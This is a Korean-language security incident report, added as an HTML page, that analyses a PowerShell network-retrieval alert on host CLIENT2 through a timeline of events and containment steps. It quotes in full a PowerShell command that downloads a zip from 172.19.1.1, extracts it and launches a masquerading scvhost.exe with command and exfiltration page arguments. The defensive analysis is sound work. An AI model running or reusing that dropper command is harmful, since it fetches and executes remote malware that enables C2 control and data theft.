@@ -1,0 +1,48 @@
+<!doctype html>
+<html lang="ko">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>alert 분석 보고서</title>
+  <style>
+    :root { color-scheme: light; --ink:#171717; --muted:#686868; --line:#d8d8d8; --paper:#fff; --soft:#f5f5f5; }
+    * { box-sizing:border-box; }
+    body { margin:0; background:#ededed; color:var(--ink); font-family:"Pretendard","Noto Sans KR",Arial,sans-serif; line-height:1.65; }
+    main { width:min(1080px,calc(100% - 32px)); margin:32px auto; padding:48px; background:var(--paper); border:1px solid var(--line); }
+    header { padding-bottom:24px; border-bottom:2px solid var(--ink); }
+    h1 { margin:0 0 16px; font-size:30px; letter-spacing:-.04em; }
+    h2 { margin:44px 0 20px; padding-bottom:9px; border-bottom:1px solid var(--line); font-size:21px; }
+    h3 { margin:28px 0 10px; font-size:16px; }
+    p { margin:10px 0; }
+    ul { margin:10px 0; padding-left:21px; }
+    .meta { display:flex; flex-wrap:wrap; gap:8px 24px; color:var(--muted); font-size:14px; }
+    .verdict { display:inline-block; margin-top:14px; padding:5px 10px; border:1px solid var(--ink); font-weight:700; font-size:13px; }
+    .summary { font-size:17px; }
+    .timeline { display:flex; gap:30px; margin:22px 0 32px; padding:0; list-style:none; overflow-x:auto; }
+    .timeline-item { position:relative; flex:1 0 160px; min-width:160px; padding:14px; border:1px solid var(--line); background:var(--soft); }
+    .timeline-item:not(:last-child)::after { content:"→"; position:absolute; right:-24px; top:45%; color:var(--muted); font-size:20px; }
+    time { display:block; font-family:Consolas,monospace; font-size:12px; color:var(--muted); }
+    .event-code { display:block; margin-top:5px; font-size:12px; font-weight:700; }
+    .timeline-item p { margin:9px 0 0; font-size:14px; }
+    .trigger { padding:16px; border-left:3px solid var(--ink); background:var(--soft); overflow-wrap:anywhere; }
+    .trigger code { font-family:Consolas,monospace; font-size:12px; }
+    .notice { padding:12px; border:1px solid var(--line); background:var(--soft); }
+    footer { margin-top:44px; padding-top:16px; border-top:1px solid var(--line); color:var(--muted); font-size:12px; }
+    @media (max-width:700px) { main { margin:0; width:100%; padding:28px 20px; border:0; } .timeline { display:block; overflow:visible; } .timeline-item { margin-bottom:34px; } .timeline-item:not(:last-child)::after { content:"↓"; right:auto; left:50%; top:auto; bottom:-30px; } }
+  </style>
+</head>
+<body><main>
+  <header>
+    <h1>alert 분석 보고서</h1>
+    <div class="meta"><span>호스트: CLIENT2.breach.local</span><span>Alert: sigma-1336fcd3f8637250f556f07d</span><span>발생 시각: 2025-01-06T10:01:08.786Z</span></div>
+    <span class="verdict">대응 필요</span>
+  </header>
+  <section><h2>1. 요약</h2><p class="summary">PowerShell 명령 이후 tmp.zip, scvhost.exe 생성과 scvhost.exe 실행 확인, Event 3 부재로 다운로드 성공과 네트워크 통신 확인 불가</p></section>
+  <section><h2>2. 분석 결과</h2><h3>이벤트 흐름</h3><ol class="timeline"><li class="timeline-item"><time>2025-01-06T10:01:08.786Z</time><span class="event-code">Event 4104</span><p>PowerShell ScriptBlock에서 Invoke-WebRequest 명령 확인</p></li><li class="timeline-item"><time>2025-01-06T10:01:13.986Z</time><span class="event-code">Event 11</span><p>tmp.zip 파일 생성</p></li><li class="timeline-item"><time>2025-01-06T10:03:04.532Z</time><span class="event-code">Event 11</span><p>scvhost.exe 파일 생성</p></li><li class="timeline-item"><time>2025-01-06T10:03:44.504Z</time><span class="event-code">Event 1</span><p>scvhost.exe 프로세스 실행</p></li></ol>
+    <h3>최초 Alert</h3><div class="trigger"><strong>PowerShell Script Block With Network Retrieval</strong><br><code>Creating Scriptblock text (1 of 1): Invoke-WebRequest -Uri &#x27;http://172.19.1.1/Bank-of-Nuthington.zip&#x27; -UseBasicParsing -OutFile &#x27;C:\Users\client2\AppData\Roaming\scvhost\tmp.zip&#x27; ; Expand-Archive -LiteralPath &#x27;C:\Users\client2\AppData\Roaming\scvhost\tmp.zip&#x27; -DestinationPath &#x27;C:\Users\client2\AppData\Roaming\scvhost\&#x27; ; Remove-Item &#x27;C:\Users\client2\AppData\Roaming\scvhost\tmp.zip&#x27; -Force -Confirm:$false ; Start-Process -WorkingDirectory &#x27;C:\&#x27; -FilePath &#x27;C:\Users\client2\AppData\Roaming\scvhost\scvhost.exe&#x27; -ArgumentList &#x27;--commands-page index.php --exfiltration-page login.php&#x27; ScriptBlock ID: 245c330e-754a-4271-bd43-e382ef0fa66e Path:</code></div>
+    <h3>조사 경위</h3><p>최초 PowerShell Script Block With Network Retrieval 알림의 명령줄에서 파일명과 IP를 피벗으로 추출했습니다. 관련 파일 생성 및 프로세스 실행 이벤트를 확인했지만 해당 IP의 네트워크 연결 이벤트는 조회되지 않았습니다.</p>
+    <h3>확인 근거</h3><ul><li>PowerShell이 Invoke-WebRequest를 사용하여 외부 IP(172.19.1.1)에서 Bank-of-Nuthington.zip 파일을 다운로드했다.</li><li>다운로드된 압축 파일에서 scvhost.exe가 추출되어 AppData\Roaming\scvhost 경로에 생성되었다.</li><li>생성된 scvhost.exe가 --commands-page 및 --exfiltration-page 인자를 포함하여 실행되었으며, 이는 C2 통신 및 데이터 유출을 시사한다.</li></ul><h3>확인되지 않은 사항</h3><ul><li>172.19.1.1로의 실제 네트워크 연결 성공 여부는 Event 3 로그 부재로 직접 확인하지 못했다.</li><li>scvhost.exe의 정확한 악성 코드 기능 및 지시 서버와의 통신 내용은 분석하지 못했다.</li></ul>
+  </section>
+  <section><h2>3. 대응 방안</h2><ul><li>CLIENT2 호스트를 격리하고 scvhost.exe 및 관련 파일을 삭제한다.</li><li>client2 계정의 활동 로그를 추가로 검토하여 추가 침해 여부를 확인한다.</li><li>172.19.1.1 IP 주소를 방화벽에서 차단하고 네트워크 트래픽을 분석한다.</li></ul></section>
+  <footer>상태: done · 분석 단계: 1 / 10 · 원본 문서 ID: 2bc22980b62d92e183059baf6ce27a00c743b4c2d2b98e908a979503a478a1e9</footer>
+</main></body></html>
